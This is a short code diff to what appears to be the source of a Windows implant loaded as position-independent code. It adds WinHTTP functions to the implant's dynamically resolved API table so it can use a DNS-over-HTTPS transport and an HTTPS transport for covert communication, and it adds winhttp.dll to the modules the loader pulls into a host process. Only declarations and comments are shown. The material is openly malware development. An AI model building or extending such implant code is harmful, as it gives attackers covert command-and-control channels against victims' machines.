@@ -225,6 +225,25 @@ HALITE_API_MOD(bind, ws2_32)
 HALITE_API_MOD(listen, ws2_32)
 HALITE_API_MOD(accept, ws2_32)
 
+/* ---- winhttp.dll (DoH transport; http transport's HTTPS variant;
+ * optional module) ----
+ * winhttp.dll exports the unsuffixed names only (no A/W counterparts -
+ * they ARE the wide variants), and a stripped host may lack the module:
+ * slots stay NULL and doh_post/http_post_tls bail out. Position is
+ * load-bearing: implant_api in pic_api.h mirrors this list field-for-field. */
+HALITE_API_MOD(WinHttpOpen, winhttp)
+HALITE_API_MOD(WinHttpConnect, winhttp)
+HALITE_API_MOD(WinHttpOpenRequest, winhttp)
+HALITE_API_MOD(WinHttpSendRequest, winhttp)
+HALITE_API_MOD(WinHttpWriteData, winhttp)
+HALITE_API_MOD(WinHttpReceiveResponse, winhttp)
+HALITE_API_MOD(WinHttpQueryDataAvailable, winhttp)
+HALITE_API_MOD(WinHttpReadData, winhttp)
+HALITE_API_MOD(WinHttpQueryHeaders, winhttp)
+HALITE_API_MOD(WinHttpSetTimeouts, winhttp)
+HALITE_API_MOD(WinHttpSetOption, winhttp)
+HALITE_API_MOD(WinHttpCloseHandle, winhttp)
+
 /* ---- runtime strings outside the api table ---- */
 
 /* Modules the PIC loader LoadLibrary()s when the host process never did (a
@@ -237,6 +256,7 @@ HALITE_OPTMOD("gdi32.dll")
 HALITE_OPTMOD("user32.dll")
 HALITE_OPTMOD("ws2_32.dll")
 HALITE_OPTMOD("iphlpapi.dll")
+HALITE_OPTMOD("winhttp.dll")
 
 /* util.c: console output through msvcrt's printf */
 HALITE_STR("msvcrt.dll")
